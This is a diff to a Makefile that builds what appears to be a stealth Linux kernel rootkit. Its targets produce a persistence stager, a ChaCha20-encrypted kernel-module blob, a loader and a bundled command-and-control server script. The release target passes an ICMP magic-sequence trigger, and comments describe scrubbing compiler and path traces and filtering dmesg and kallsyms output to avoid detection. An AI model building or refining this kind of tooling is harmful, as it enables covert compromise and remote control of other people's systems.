@@ -32,7 +32,7 @@ RELEASE_DIR = $(NCH_DIR)/dist
 STAGER_SRC = $(NCH_DIR)/persist/stager.c
 CHACHA_SRC = $(NCH_DIR)/loader/chacha20.c
 CHACHA_TOOL_SRC = $(NCH_DIR)/loader/chacha_tool.c
-LOADER_SRC = $(NCH_DIR)/loader/loader.c
+LOADER_SRC = $(NCH_DIR)/loader/loader.c $(NCH_DIR)/loader/hmac_sha256.c
 BLOB_KEY_FILE = $(NCH_DIR)/.blob_key
 
 # Kernel module build
@@ -271,7 +271,7 @@ release-strip:
 		objcopy --remove-section=.comment $(KO) 2>/dev/null || true; \
 	fi
 
-release-artifacts: $(RELEASE_DIR)/stager $(RELEASE_DIR)/chacha_tool $(RELEASE_DIR)/loader $(RELEASE_DIR)/blob.bin
+release-artifacts: release-precheck $(RELEASE_DIR)/stager $(RELEASE_DIR)/chacha_tool $(RELEASE_DIR)/loader $(RELEASE_DIR)/blob.bin
 	@cp $(NCH_DIR)/server/c2_session.py $(RELEASE_DIR)/c2_session.py
 	@echo ""
 	@echo "=== RELEASE for kernel $(TARGET_KVER) ==="
@@ -328,8 +328,10 @@ $(RELEASE_DIR)/blob.bin: $(KO) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(R
 	$(RELEASE_DIR)/chacha_tool enc $$(cat $(BLOB_KEY_FILE)) < $(KO) > $@
 
 # ---- Release: all artifacts in one command ----
-release: clean release-precheck
-	$(MAKE) all
+release:
+	+$(MAKE) clean
+	+$(MAKE) release-precheck ICMP_MAGIC_SEQ=$(ICMP_MAGIC_SEQ)
+	+$(MAKE) all ICMP_MAGIC_SEQ=$(ICMP_MAGIC_SEQ)
 	@# release-strip drops debug/unneeded locals, scrubs the absolute build
 	@# path, the compiler identification and the source paths embedded by
 	@# WARN sites, and removes .comment. The dmesg and kallsyms filters match
@@ -356,4 +358,4 @@ test:
 
 endif # !KERNELRELEASE
 
-.PHONY: all clean release release-kver release-artifacts test
+.PHONY: all clean release release-kver release-artifacts release-precheck release-strip _release-kver test
